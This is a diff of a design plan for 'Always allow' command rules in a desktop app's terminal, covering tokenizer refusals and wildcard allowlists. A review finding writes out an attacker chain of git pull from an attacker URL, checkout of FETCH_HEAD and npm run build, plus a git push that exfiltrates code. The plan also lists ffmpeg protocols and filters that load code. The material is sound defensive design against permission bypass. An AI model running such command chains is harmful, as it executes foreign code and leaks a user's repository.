@@ -1,8 +1,8 @@
 # Desktop terminal: Always allow for runs (desktop only), then shared chats and heavy jobs
 
 - Date (UTC): 2026-12-01 15:43 (revised after two reviews, product and security, the same day)
-- Branch: `feat/terminal-always-shared`. It holds this plan only; the build is in two PRs.
-- Status: in progress
+- Branch: `feat/terminal-always-shared` holds PR 1 (#918). PR 2 (#919) is `feat/terminal-shared-chats`, stacked on it.
+- Status: built; both PRs open, review fixes of 2026-12-02 in (see Result)
 - Where: desktop (E), shared, server chat (B). Why: the owner's three decisions of 2026-12-01 about the terminal that
   shipped in 0.32.0 (#847, #850, #894). Code owner: pras. Product owner: Dion.
 - Version impact: minor. People get a new choice (Always allow), and shared chats get the terminal. Older apps keep
@@ -111,7 +111,9 @@ New pure module `desktop/src/common/terminal-rules.ts`, run only by the desktop 
    - a no-break space, a zero-width character or any other Unicode space or format character outside quotes. Inside
      quotes too, if it is next to an operator;
    - an unquoted `#`. Interactive zsh does not treat it as a comment, so we never do either;
-   - `!` unquoted or inside double quotes (history expansion), or a leading `^`;
+   - `!` unquoted or inside double quotes (history expansion), and `^` anywhere outside quotes (history expansion, and
+     zsh's `EXTENDED_GLOB` reads `^a.txt` as "every file but a.txt");
+   - any control character: a newline, a carriage return, a tab (the shell reads them as separators or keys);
    - any unquoted `(`, `)`, `{` or `}`. This covers subshells, groups, `$(…)`, `<(…)`, functions and brace expansion;
    - backticks anywhere outside single quotes;
    - a `$` in the command word, or an unquoted glob in the command word;
@@ -152,8 +154,27 @@ New pure module `desktop/src/common/terminal-rules.ts`, run only by the desktop 
 10. **Which parts may get a rule ending in ` *`.** There is a fixed allowlist, in one table with a test.
     - The program alone, for example `ffmpeg *`, `ffprobe *`, `magick *`, `make *`.
     - The program with a subcommand, for example `npm run *`, `npm test *`, `npm start *`, `pnpm run *`, `yarn run *`,
-      `bun run *`, `bun test *`, `git commit *`, `git add *`, `git checkout *`, `git switch *`, `git pull *`,
-      `git push *`, `cargo build *`, `cargo test *`, `cargo check *`, `go build *`, `go test *`.
+      `bun run *`, `bun test *`, `git commit *`, `git add *`, `cargo build *`, `cargo test *`, `cargo check *`,
+      `go build *`, `go test *`.
+    - **git that reaches another repository (review of #918, 2026-12-02).** `git pull *`, `git checkout *` and
+      `npm run *` together ran an attacker's code with no click: `git pull https://attacker/x.git main`, then
+      `git checkout FETCH_HEAD`, then `npm run build`. `git push https://attacker/x.git HEAD` sent the code away.
+      - `git checkout`, `switch`, `pull`, `push` and every other git subcommand outside the table get the exact line
+        only. A ` *` rule kept from an older build does not cover them.
+      - Asked every time, with no Always, also as an exact line: an address (`://`, `user@host:`, `host.name:path`,
+        `x::…`, a `.git` path, `file:`) in `pull`, `push`, `fetch`, `clone`, `ls-remote`, `remote`, `archive` or
+        `request-pull`; a repository that is not a plain remote name (a path, also one inside the folder);
+        `FETCH_HEAD`, `ORIG_HEAD` and the other refs of the last fetch or merge, in any git command; `git submodule`
+        (it reads addresses from `.gitmodules`).
+      - Why this is the safest choice that keeps the intent: commits and adds still run with one rule; pulls, pushes
+        and branch changes to the folder's own remote need one press each time, or an exact rule the person saw in
+        full.
+    - **ffmpeg, ffprobe and magick (review of #918, 2026-12-02).** `ffmpeg *` stays, but these are asked every time
+      with no Always: a `\` in a word (filter strings have their own escapes: `movie=\/Users\/…`), `://` anywhere
+      (also an output to `http://…`), a protocol or coder name anywhere in a word (`file:`, `pipe:`, `tcp:`, `concat:`,
+      `subfile:`, ...), the filters and formats that load a program from a file (`ladspa`, `lv2`, `frei0r`, `zmq`,
+      vapoursynth, avisynth). A path the app cannot resolve counts as outside (asked); only a new file in a folder
+      that is there counts as inside.
     - Package runners when the package is already in the folder. `npx`/`bunx <pkg> <subcommand> *`, for example
       `npx remotion render *` or `npx hyperframes render *`, is allowed when `<pkg>` is a plain name and
       `node_modules/.bin/<pkg>` exists under the folder's realpath (so nothing is downloaded). The same holds for
@@ -327,8 +348,9 @@ PR 1 unit tests:
 - **`tests/unit/e-terminal-rules.test.ts` (new):**
   - the Claude Code pattern table: exact, ` *`, `ls *` against `lsof`, `ls*`, `:*`;
   - compound lines: every part must match, a trailing `&&` asks;
-  - characters refused by the tokenizer: `#`, `!` unquoted and inside double quotes, leading `^`, `( ) { }` anywhere
-    unquoted, backticks, NBSP and zero-width characters, `$` in the command word;
+  - characters refused by the tokenizer: `#`, `!` unquoted and inside double quotes, `^`, `( ) { }` anywhere
+    unquoted, backticks, control characters (newline, carriage return, tab), NBSP and zero-width characters, `$` in
+    the command word;
   - fish and Windows: always asked;
   - wrappers and `xargs`; safe and unsafe environment variables;
   - paths written as `/usr/bin/x` and `./x`;
@@ -472,4 +494,10 @@ Only one needs the owner. Everything else is the normal thing, decided above.
 
 ## Result
 
-Filled in at the end.
+- **PR 1, #918** (`feat/terminal-always-shared`): (a)–(f) built. Review fixes of 2026-12-02: git that reaches another
+  repository (b.10), ffmpeg escapes, addresses and code-loading filters (b.10), control characters and `^` in the
+  tokenizer (b.4), a path that cannot be resolved counts as outside, the removal queue dropped on a sign-out or a
+  change of person, the person check before every other check, and behaviour tests for tabs per person, the person
+  check and the pane-only Always (`tests/unit/e-terminal-tabs.test.ts`).
+- **PR 2, #919** (`feat/terminal-shared-chats`): (g)–(j) built, stacked on #918.
+- Neither PR is merged yet.
